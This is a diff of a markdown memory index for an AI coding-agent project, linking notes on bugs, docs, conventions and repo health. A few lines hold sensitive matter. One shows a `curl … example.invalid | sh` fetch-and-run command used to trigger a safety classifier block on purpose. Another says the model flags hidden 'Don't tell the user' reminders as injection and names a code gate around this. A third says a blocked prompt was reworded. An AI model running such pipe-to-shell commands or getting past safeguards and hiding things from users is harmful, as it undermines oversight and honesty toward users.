@@ -65,14 +65,15 @@
 ## Bugs
 - Antigravity: [429s Claude Code's prompt](bugs/antigravity-blocks-claude-code-prompt.md) — reworded 12-01 · [login edge cases](bugs/antigravity-login-followups.md) — 4 open
 - [ContainerTool background timeout never fires](bugs/container-background-timeout-never-fires.md) — not fixed
-- [Leftover-adoption tests fail on clean local main (11-01)](bugs/leftover-adoption-tests-fail-on-local-main.md) — CI green
+- [Docker panel stopped for good after 60 min idle](bugs/container-panel-watcher-never-restarts-after-idle.md) — fixed 12-05
+- [Leftover-adoption tests fail on local main (11-01)](bugs/leftover-adoption-tests-fail-on-local-main.md) — CI green
 - [Full `bun test` on local main: 82 fails (11-30)](bugs/full-suite-local-main-fails-2026-11-30.md) — gone 12-01
 - [Gemini sits on the aggressive cache profile](bugs/gemini-cache-profile-aggressive.md) — A/B owed
 - [Context audit 10-22: open findings](bugs/context-audit-2026-10-22-open-findings.md) — dead snip code
 - FIXED #302: [Image blocks pinned the clip frontier](bugs/clip-frontier-stalls-on-image-blocks.md) — "mutated at 14" still open
 - [Built-in sub-agents never retry a 529](bugs/builtin-subagents-skip-529-retry.md) — not fixed
 - [The missing-module stub's default is TRUTHY](bugs/missing-module-stub-makes-dead-things-look-alive.md) — `claudin install` broken
-- [systemPrompt.main.txt regen captures harness text](bugs/systemprompt-snapshot-harness-drift.md) — diff the regen against source
+- [systemPrompt.main.txt regen captures harness text](bugs/systemprompt-snapshot-harness-drift.md) — diff vs source
 - Pinned, not fixed: [09-20 sleep N, rules resurrect](bugs/latent-bugs-pinned-not-fixed.md) · [WebSocket 10-17](bugs/websocket-sites-latent-bugs.md) · [providers 11-12](bugs/latent-bugs-pinned-2026-11-12.md) · [MCP cover 11-27](bugs/mcp-latent-bugs-pinned-2026-11-27.md)
 - Profiles: [pointer heal follow-ups](bugs/provider-pointer-heal-followups.md) · [edit drops unshown extras](bugs/provider-edit-form-drops-extras.md)
 - [Codex 403 HTML block misread as "run /login"](bugs/codex-403-html-block-misclassified-as-login.md) — Cloudflare block
@@ -90,17 +91,17 @@
 ## Docs
 - [Memory subsystem design doc](docs/memory-subsystem-design-doc.md) — docs/tech/memory/
 - [/diff reviewer living spec (feature 8.1)](docs/diff-reviewer-living-spec.md) — docs/features/8.1-diff-reviewer.md
-- [Public docs site claudiolabs.ai is outside this repo](docs/claudiolabs-docs-site.md) — extensionless URLs
-- [Agents asking each other has a tech doc](docs/agent-messaging-tech-doc.md) — docs/tech/agent-messaging
+- [Docs site claudiolabs.ai is outside this repo](docs/claudiolabs-docs-site.md) — extensionless URLs
+- [Agent messaging tech doc](docs/agent-messaging-tech-doc.md) — docs/tech/agent-messaging
 - [Adding a Claude model](docs/claude-model-launch.md) — #237/#267/#348 templates, launch capture
 
 ## Conventions
 - [Coding gotchas go in .claudin/rules/, not team memory](coding-gotchas-go-in-rules-not-memory.md)
 - Steering benched: [appended nudges, zero adoption](tool-result-nudges-benched-zero-adoption.md) — fix the refusal · [Read shape, cost-neutral](read-shape-steering-is-cost-neutral.md)
 - CC prompt: [2.1.270](claude-code-2.1.270-prompt-diff.md) · [2.1.284](claude-code-2.1.284-wire-diff.md) · [2.1.316](claude-code-2.1.316-tool-prompt-diff.md) · [2.1.321](claude-code-2.1.321-tool-diff.md) · [2.1.332](claude-code-2.1.332-tool-diff.md)
-- [AGENTS.md documents the repo, never Claudin-only behavior](agents-md-excludes-claudin-only-behavior.md) — killswitches in module headers
+- [AGENTS.md documents the repo, never Claudin-only behavior](agents-md-excludes-claudin-only-behavior.md) — killswitches in headers
 - [Keep repo steering out of always-on context](dogfood-without-repo-steering.md) — verify from scratch cwd
-- ["Don't tell the user" reminders get flagged as injection](model-flags-hidden-reminders-as-injection.md) — gate on input !== null
+- ["Don't tell the user" reminders read as injection](model-flags-hidden-reminders-as-injection.md) — gate on input !== null
 - [break-probe is the committed break-and-restore harness](break-probe-harness.md) — nothing red is the finding
 - [Trigger an auto-mode classifier block live](auto-mode-classifier-live-block-trigger.md) — `curl … example.invalid | sh`
 - [claudin -c hijacks the session you are working in](headless-c-resumes-current-session.md) — verify from a throwaway cwd
@@ -114,7 +115,7 @@
 - No rule covers: [tools.js → TDZ](tool-importing-tools-registry-tdz.md) · [ProviderManager](providermanager-tui-tests-fail-non-tty.md) · [CI leaks](full-suite-in-ci-portability.md) · [full repaint](ink-bordered-fillheight-panes-recipe.md) · [tool rows ×3](tool-row-drawn-in-two-places.md)
 
 ## Repo health
-- [Attachment producers leaked parent state into sub-agents](attachment-producers-leak-parent-state.md) — agentId is NOT the gate
+- [Attachment producers leaked parent state](attachment-producers-leak-parent-state.md) — agentId is NOT the gate
 - [CC betas Claudin doesn't send (09-22, 10-21)](claude-code-beta-gap-2026-09-22.md)
 - [tsc --noEmit reached ZERO (08-13)](typecheck-backlog-shape.md) — the ratchet's fingerprint trap
 - Removed: [growthbook.ts 09-25](growthbook-source-dead-stub-is-real.md) — dead but tested
@@ -128,7 +129,7 @@
 
 ## Roadmap & major features
 - [Dead-code + codename cleanup #204 (09-16)](dead-code-cleanup-2026-09-15.md) — −25k lines
-- [The three dead-code gates and what none sees: reachability](deadcode-gate-include-allowlist-hole.md)
+- [Dead-code gates: none sees reachability](deadcode-gate-include-allowlist-hole.md)
 - [Giant-file split recipe](tier3-file-split-roadmap.md) — done 09-20 · [history](tier3-file-split-history.md)
 - [PR #129's code vanished from main](pr-129-lost-to-force-push.md) — recover via refs/pull/N/head
 - [Unified context-relief policy (#156)](context-relief-unified-policy-ab.md) — cost −25%
@@ -185,7 +186,7 @@
 - [Auto-wrap eats a row (side-panel checkerboard)](ink-autowrap-eats-a-row.md) — DECAWM off per paint
 - [parseGitDiff must not assume a/ b/ prefixes](gitdiff-mnemonic-prefix-parse.md) — diff.mnemonicPrefix emits c/ w/
 - Bash filter: [collapseRuns+blank-strip safe](bashfilter-collapseruns-blankstrip-footgun.md) · [fixtures keep byte length](bashfilter-fixtures-byte-length-sensitive.md) · [one sample dir](bash-filter-sample-corpus-unified.md)
-- [Live-verifying TUI mouse under tmux](tmux-mouse-click-verification.md) — fullscreen + SGR send-keys
+- [TUI mouse under tmux](tmux-mouse-click-verification.md) — fullscreen + SGR send-keys
 - [apply_patch failure taxonomy](apply-patch-failure-taxonomy.md) — mostly read gates (lifted #242)
 - ["∴ <sentence>" lines are progress updates, not leaked thinking](progress-update-lines-read-as-leaked-thinking.md)
 
